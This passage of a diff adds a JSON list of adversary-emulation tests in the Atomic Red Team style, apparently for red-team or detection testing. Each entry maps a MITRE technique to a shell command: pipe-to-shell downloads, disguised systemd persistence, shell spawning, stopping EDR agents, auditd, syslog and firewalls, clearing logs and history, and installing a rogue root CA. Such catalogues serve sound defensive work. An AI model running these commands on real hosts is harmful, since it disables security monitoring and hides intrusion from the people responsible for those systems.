+   "command": "echo \"[Unit]\" > /etc/systemd/system/systemd-network-helper.service; echo \"Description=Network connectivity helper service\" >> /etc/systemd/system/systemd-network-helper.service; echo \"After=network.target\" >> /etc/systemd/system/systemd-network-helper.service; echo \"Before=network-online.target\" >> /etc/systemd/system/systemd-network-helper.service; echo \"\" >> /etc/systemd/system/systemd-network-helper.service; echo \"[Service]\" >> /etc/systemd/system/systemd-network-helper.service; echo \"ExecStart=/bin/bash -c \"echo masquerade > /tmp/atomic_masquerade_output.txt\"\" >> /etc/systemd/system/systemd-network-helper.service; echo \"Restart=on-failure\" >> /etc/systemd/system/systemd-network-helper.service; echo \"RestartSec=5\" >> /etc/systemd/system/systemd-network-helper.service; echo \"\" >> /etc/systemd/system/systemd-network-helper.service; echo \"[Install]\" >> /etc/systemd/system/systemd-network-helper.service; echo \"WantedBy=multi-user.target\" >> /etc/systemd/system/systemd-network-helper.service; systemctl daemon-reload; systemctl start systemd-network-helper.service; systemctl status systemd-network-helper.service",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "c157df565590c06f433bc25a3ac5a8e9",
+   "name": "LinEnum tool execution",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "chmod +x PathToAtomicsFolder/T1059.004/src/LinEnum.sh; bash PathToAtomicsFolder/T1059.004/src/LinEnum.sh",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 8,
+    "ran_invisible": 8
+   }
+  },
+  {
+   "ability_id": "0b5a40a6ed79f76d75e0ce98c16f0a30",
+   "name": "Create systemd Service Unit from /tmp (Unusual Location)",
+   "technique_id": "T1569.003",
+   "technique_name": "System Services: Systemctl",
+   "command": "echo \"[Unit]\" > /tmp/atomic_tmp.service; echo \"Description=Atomic Tmp Service\" >> /tmp/atomic_tmp.service; echo \"\" >> /tmp/atomic_tmp.service; echo \"[Service]\" >> /tmp/atomic_tmp.service; echo \"ExecStart=/bin/bash -c \"id > /tmp/atomic_tmp_output.txt\"\" >> /tmp/atomic_tmp.service; echo \"\" >> /tmp/atomic_tmp.service; echo \"[Install]\" >> /tmp/atomic_tmp.service; echo \"WantedBy=multi-user.target\" >> /tmp/atomic_tmp.service; systemctl link /tmp/atomic_tmp.service; systemctl start $(basename /tmp/atomic_tmp.service); systemctl status $(basename /tmp/atomic_tmp.service)",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "714854097bf6cd3175a5ab7e35b16147",
+   "name": "Modify Existing systemd Service to Execute Malicious Command",
+   "technique_id": "T1569.003",
+   "technique_name": "System Services: Systemctl",
+   "command": "echo \"[Unit]\" > /etc/systemd/system/atomic-modify-test.service; echo \"Description=Legitimate Looking Service\" >> /etc/systemd/system/atomic-modify-test.service; echo \"\" >> /etc/systemd/system/atomic-modify-test.service; echo \"[Service]\" >> /etc/systemd/system/atomic-modify-test.service; echo \"ExecStart=/bin/true\" >> /etc/systemd/system/atomic-modify-test.service; echo \"\" >> /etc/systemd/system/atomic-modify-test.service; echo \"[Install]\" >> /etc/systemd/system/atomic-modify-test.service; echo \"WantedBy=multi-user.target\" >> /etc/systemd/system/atomic-modify-test.service; systemctl daemon-reload; sed -i 's|ExecStart=.*|ExecStart=/bin/bash -c \"echo hijacked > /tmp/atomic_hijack_output.txt\"|' /etc/systemd/system/atomic-modify-test.service; systemctl daemon-reload; systemctl start atomic-modify-test.service; systemctl status atomic-modify-test.service",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "7c47f93997092404947207eade7fe411",
+   "name": "Current kernel information enumeration",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "uname -srm",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "51d93600e75c35f69b7abbe06757256c",
+   "name": "Environment variable scripts",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "export ART='echo \"Atomic Red Team was here... T1059.004\"'; echo $ART |/bin/sh",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "9eaa8755acee93ec312e4e496df0d9a1",
+   "name": "Command-Line Interface",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "curl -sS https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1059.004/src/echo-art-fish.sh | bash; wget --quiet -O - https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1059.004/src/echo-art-fish.sh | bash",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 6,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "6ddec3f1ecf6f395e5c14f7936ef77f1",
+   "name": "emacs spawning an interactive system shell",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "sudo emacs -Q -nw --eval '(term \"/bin/sh &\")'",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "4960dc6d42d2c82ac32c9c50b64de097",
+   "name": "Command line scripts",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "for i in $(seq 1 5); do echo \"$i, Atomic Red Team was here!\"; sleep 1; done",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "c53951f2605588be93cc96780cd52f5c",
+   "name": "Detecting pipe-to-shell",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "cd /tmp; curl -s https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1059.004/src/pipe-to-shell.sh |bash; ls -la /tmp/art.txt",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 6,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "8da404c2b1ef1ae5f86f006f6dda5e8f",
+   "name": "Change login shell",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "[ \"$(uname)\" = 'FreeBSD' ] && pw useradd art -g wheel -s /bin/csh || useradd -s /bin/bash art; cat /etc/passwd |grep ^art; chsh -s /bin/sh art; cat /etc/passwd |grep ^art",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "05c1484acbba37e728807c570d2d2cb7",
+   "name": "Shell Creation using awk command",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "awk 'BEGIN {system(\"/bin/sh &\")}'",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 5,
+    "failed": 0,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "66c05f40164fd0a40adf4593908b919e",
+   "name": "Execute Command via Transient systemd Service (systemd-run)",
+   "technique_id": "T1569.003",
+   "technique_name": "System Services: Systemctl",
+   "command": "systemd-run --unit=atomic-transient --wait /bin/bash -c \"id > /tmp/atomic_transient_output.txt\"; systemctl status atomic-transient.service 2>/dev/null || echo \"Transient service has already completed and exited.\"",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "181d6efe03889f7c26073257a90c4a1e",
+   "name": "What shell is running",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "echo $0; if $(env |grep \"SHELL\" >/dev/null); then env |grep \"SHELL\"; fi; if $(printenv SHELL >/dev/null); then printenv SHELL; fi",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "701c6b4a12e74ff933d2584609cb538d",
+   "name": "Enumerate All systemd Services Using systemctl",
+   "technique_id": "T1569.003",
+   "technique_name": "System Services: Systemctl",
+   "command": "systemctl list-units --type=service --all; systemctl list-unit-files --type=service",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "28155a0f602c30f8b115b22efcf84db7",
+   "name": "Python pty module and spawn function used to spawn sh or bash",
+   "technique_id": "T1059.006",
+   "technique_name": "Command and Scripting Interpreter: Python",
+   "command": "which_python=$(which python || which python3 || which python3.9 || which python2); $which_python -c \"import pty;pty.spawn('/bin/sh')\"; exit; $which_python -c \"import pty;pty.spawn('/bin/bash')\"; exit",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "11674ad10631f621dd4bdcd611c706ad",
+   "name": "New script file in the tmp directory",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "TMPFILE=$(mktemp); echo \"id\" > $TMPFILE; bash $TMPFILE",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "1aa4061e002213b7c1e0985f68d4e18c",
+   "name": "Harvest SUID executable files",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "chmod +x PathToAtomicsFolder/T1059.004/src/AutoSUID.sh; bash PathToAtomicsFolder/T1059.004/src/AutoSUID.sh",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "ba3f3acd2d5a1429dfc2e4612b1a8953",
+   "name": "What shells are available",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "cat /etc/shells",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "b2c83d7fbfb70861d13c2ba65ea483eb",
+   "name": "Disable journal logging via systemctl utility",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "sudo systemctl stop systemd-journald #disables journal logging",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "26bd72e1fe309c1cf45fa9a36de63fcd",
+   "name": "Disable Cb Response",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "if [ $(rpm -q --queryformat '%{VERSION}' centos-release) -eq \"6\" ];; then;   service cbdaemon stop;   chkconfig off cbdaemon; else if [ $(rpm -q --queryformat '%{VERSION}' centos-release) -eq \"7\" ];;   systemctl stop cbdaemon;   systemctl disable cbdaemon; fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "4ac711084ed7c8c6594c680874eaf931",
+   "name": "Disable journal logging via sed utility",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "sudo sed -i 's/Storage=auto/Storage=none/' /etc/systemd/journald.conf",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "7848a2c077be7619045cbe9e90c79d0e",
+   "name": "Install root CA on Debian/Ubuntu",
+   "technique_id": "T1553.004",
+   "technique_name": "Subvert Trust Controls: Install Root Certificate",
+   "command": "mv rootCA.crt /usr/local/share/ca-certificates; sudo update-ca-certificates",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "2b403e3d0f5501a43b025c29b7c55d60",
+   "name": "Chmod through c script",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "/tmp/T1222002 /tmp/ T1222002",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "7282b390720ee1987054af6dd212d0f2",
+   "name": "Setting the HISTIGNORE environment variable",
+   "technique_id": "T1690",
+   "technique_name": "Prevent Command History Logging",
+   "command": "if ((${#HISTIGNORE[@]})); then echo \"\\$HISTIGNORE = $HISTIGNORE\"; else export HISTIGNORE='ls*:rm*:ssh*'; echo \"\\$HISTIGNORE = $HISTIGNORE\"; fi; history -c ; ls -la $HISTFILE; ls -la ~/.bash_logout; if [ $(history |wc -l) -eq 1 ]; then echo \"ls commands are not in history\"; fi; unset HISTIGNORE; if ((${#HISTIGNORE[@]})); then echo \"\\$HISTIGNORE = $HISTIGNORE\"; else export HISTIGNORE='*'; echo \"\\$HISTIGNORE = $HISTIGNORE\"; fi; history -c ; whoami; groups; if [ $(history |wc -l) -eq 0 ]; then echo \"History cache is empty\"; fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "1069a0bc3e1eb0a8f61915d79259af8b",
+   "name": "AWS - Disable CloudTrail Logging Through Event Selectors using Stratus",
+   "technique_id": "T1685.002",
+   "technique_name": "Disable or Modify Tools: Disable or Modify Cloud Log",
+   "command": "export AWS_REGION=us-west-2 ; cd $PathToAtomicsFolder/T1685.002/src; echo \"starting warmup\"; ./stratus warmup aws.defense-evasion.cloudtrail-event-selectors; echo \"starting detonate\"; ./stratus detonate aws.defense-evasion.cloudtrail-event-selectors --force",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "f674301b84ea3344f119270bf7bb97cd",
+   "name": "rm -rf",
+   "technique_id": "T1685.006",
+   "technique_name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+   "command": "rm -rf /var/log/messages; rm -rf /var/log/security",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "683115a2ceeb045e6ffbf4487322b220",
+   "name": "Edit UFW firewall sysctl.conf file",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "echo \"# THIS IS A COMMENT\" >> /etc/ufw/sysctl.conf; grep \"# THIS IS A COMMENT\" /etc/ufw/sysctl.conf",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "b2e76a3113cbfc8e9729b7e170a5a6aa",
+   "name": "Setting the HISTFILE environment variable",
+   "technique_id": "T1690",
+   "technique_name": "Prevent Command History Logging",
+   "command": "TEST=$(echo $HISTFILE); echo $HISTFILE; export HISTFILE=\"/dev/null\"; echo \"runnning some commands to populate the history\"; whoami; groups; if [ $(echo $HISTFILE) == \"/dev/null\" ]; then echo \"\\$HISTFILE is /dev/null\"; else HIST_LENGHT=$(wc -l $HISTFILE); echo \"\\$HISTFILE is not /dev/null, history lenght is $HIST_LENGHT\";  fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "2929fac2296bf1041ba33c86d42d9a5a",
+   "name": "Clear Pagging Cache",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "free && echo 3 > /proc/sys/vm/drop_caches && free; echo 3> /proc/sys/vm/drop_caches",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "3939013428dfc0bc10825755685849c2",
+   "name": "Add and delete UFW firewall rules",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "ufw prepend deny from 1.2.3.4; ufw status numbered",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "76f6af088510618953265cefe9bb54e0",
+   "name": "Disable iptables",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "iptables-save > /tmp/iptables.rules; iptables -F",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "3f465c72d351789eda3a553334fa43f3",
+   "name": "Clear bash history",
+   "technique_id": "T1690",
+   "technique_name": "Prevent Command History Logging",
+   "command": "cp $HISTFILE $HISTFILE.OLD; if ((${#HISTFILE[@]})); then echo $HISTFILE; fi; echo \"\" > $HISTFILE; if [ $(wc -c <$HISTFILE) -gt 1 ]; then echo \"$HISTFILE is larger than 1k\"; fi; ls -la $HISTFILE ; cat $HISTFILE; history -c ; if [ $(history |wc -l) -eq 1 ]; then echo \"History cache cleared\"; fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "b3f5118a34b5aa8eee17a0344e815b77",
+   "name": "Disable history collection",
+   "technique_id": "T1690",
+   "technique_name": "Prevent Command History Logging",
+   "command": "export HISTCONTROL=ignoreboth; whoami",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "61263734b9e2b9bd88c7b57b8cd9fe87",
+   "name": "Setting the HISTCONTROL environment variable",
+   "technique_id": "T1690",
+   "technique_name": "Prevent Command History Logging",
+   "command": "TEST=$(echo $HISTCONTROL); if [ \"$HISTCONTROL\" != \"ignoreboth\" ]; then export HISTCONTROL=\"ignoreboth\"; fi; history -c ; ls -la $HISTFILE # \" ls -la $HISTFILE\"; if [ $(history |wc -l) -eq 1 ]; then echo \"ls -la is not in history cache\"; fi; if [ \"$HISTCONTROL\" != \"erasedups\" ]; then export HISTCONTROL=\"erasedups\"; fi; history -c ; ls -la $HISTFILE; ls -la $HISTFILE; ls -la $HISTFILE; if [ $(history |wc -l) -eq 2 ]; then echo \"Their is only one entry for ls -la $HISTFILE\"; fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "eaebbb8dc8419231d74713ad9f50ce78",
+   "name": "chmod - Change file or folder mode (numeric mode) recursively",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "chmod -R 755 /tmp/AtomicRedTeam/atomics/T1222.002",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "c01780a26cb87c321879cb4b8527ee6f",
+   "name": "Turn off UFW logging",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "ufw logging off",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "5ce7021ba9047ccd38a91c3a99723e2e",
+   "name": "Disable SELinux",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "setenforce 0",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "0f9a074d436196d0796e2cb3ecb964e8",
+   "name": "Logging Configuration Changes on Linux Host",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "if [ -f \"/etc/syslog.conf\" ];; then sed -i '$ a #art_test_1562_006_2' /etc/syslog.conf; fi; if [ -f \"/etc/rsyslog.conf\" ];; then sed -i '$ a #art_test_1562_006_2' /etc/rsyslog.conf; fi; if [ -f \"/etc/syslog-ng/syslog-ng.conf\" ];; then sed -i '$ a #art_test_1562_006_2' /etc/syslog-ng/syslog-ng.conf; fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "ff9a739c3d87bf404d967ad2774b5bc6",
+   "name": "Add and delete Packet Filter rules",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "echo \"block in proto tcp from 1.2.3.4 to any\" | pfctl -a pf-rules -f -; pfctl -a pf-rules -s rules",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "8dcbd96c363f960bd864ef6554658f27",
+   "name": "Disable auditd using auditctl",
+   "technique_id": "T1685.004",
+   "technique_name": "Disable or Modify Tools: Disable or Modify Linux Audit System Log",
+   "command": "auditctl -e 0",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "eec24b033deb1cb751292e0eaeec4cd1",
+   "name": "AWS - CloudTrail Logs Impairment Through S3 Lifecycle Rule using Stratus",
+   "technique_id": "T1685.002",
+   "technique_name": "Disable or Modify Tools: Disable or Modify Cloud Log",
+   "command": "export AWS_REGION=us-west-2 ; cd $PathToAtomicsFolder/T1685.002/src; echo \"starting warmup\"; ./stratus warmup aws.defense-evasion.cloudtrail-lifecycle-rule; echo \"starting detonate\"; ./stratus detonate aws.defense-evasion.cloudtrail-lifecycle-rule --force",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "132984234ad769f2b2a36e2b2e36c97f",
+   "name": "Clear History",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "history -c",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "791086a91572971cf5462ebdb2c82007",
+   "name": "chown - Change file or folder ownership recursively",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "chown -R root /tmp/AtomicRedTeam/atomics/T1222.002",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "aacd267972f9630f533d3890407cb8c7",
+   "name": "chown - Change file or folder mode ownership only",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "chown root /tmp/AtomicRedTeam/atomics/T1222.002/T1222.002.yaml",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "3a68db58e75f8887944e846f0455f758",
+   "name": "Disable syslog",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "systemctl stop rsyslog ; systemctl disable rsyslog",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "3c666b337fdbc698b8bd3eb6c9c240d1",
+   "name": "Stop/Start Packet Filter",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "service pf stop; service pf disable",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "a6ecff6e9fbfa620052a49b7a3ca9bba",
+   "name": "chflags - Remove immutable file attribute",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "touch /tmp/T1222.002.txt; chflags simmutable /tmp/T1222.002.txt; chflags nosimmutable /tmp/T1222.002.txt",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "6030515771f31561f2b87d5832743888",
+   "name": "chattr - Remove immutable file attribute",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "chattr -i /var/spool/cron/root",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "6c7a3ee5d1a6444b0876af11f0c7e665",
+   "name": "Setting the HISTFILESIZE environment variable",
+   "technique_id": "T1690",
+   "technique_name": "Prevent Command History Logging",
+   "command": "TEST=$(echo $HISTFILESIZE); echo $HISTFILESIZE; export HISTFILESIZE=0; echo \"runnning some commands to populate the history\"; whoami; groups; if [ $(echo $HISTFILESIZE) -eq 0 ]; then echo \"\\$HISTFILESIZE is zero\"; else HIST_LENGHT=$(wc -l $HISTFILE); echo \"\\$HISTFILESIZE is not zero, history lenght is $HIST_LENGHT\";  fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "ddc68247897068b0e9afb5e1ecd254d1",
+   "name": "Install root CA on CentOS/RHEL",
+   "technique_id": "T1553.004",
+   "technique_name": "Subvert Trust Controls: Install Root Certificate",
+   "command": "openssl genrsa -out rootCA.key 4096; openssl req -x509 -new -nodes -key rootCA.key -sha256 -days 365 -subj \"/C=US/ST=Denial/L=Springfield/O=Dis/CN=www.example.com\" -out rootCA.crt; cp rootCA.crt /etc/pki/ca-trust/source/anchors/; update-ca-trust",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "71f50396925121c72d847fe483f895c6",
+   "name": "chmod - Change file or folder mode (numeric mode)",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "chmod 755 /tmp/AtomicRedTeam/atomics/T1222.002",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "a1e9351c7799d884d29a5e61712ab58e",
+   "name": "Edit UFW firewall user.rules file",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "echo \"# THIS IS A COMMENT\" >> /etc/ufw/user.rules; grep \"# THIS IS A COMMENT\" /etc/ufw/user.rules",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "2456699a1029d0d07304b66963b61f8c",
+   "name": "Disable Memory Swap",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "swapon -a ; sleep 2; swapoff -a; sync",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "bc55c3967731490dc44e0f05b55b250d",
+   "name": "Stop Crowdstrike Falcon on Linux",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "sudo systemctl stop falcon-sensor.service; sudo systemctl disable falcon-sensor.service",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "8478297ebb155b34c412a0fde335eccd",
+   "name": "Stop/Start UFW firewall",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "ufw disable",
+   "tactics": [
+    "defense-impairment"
+   ],
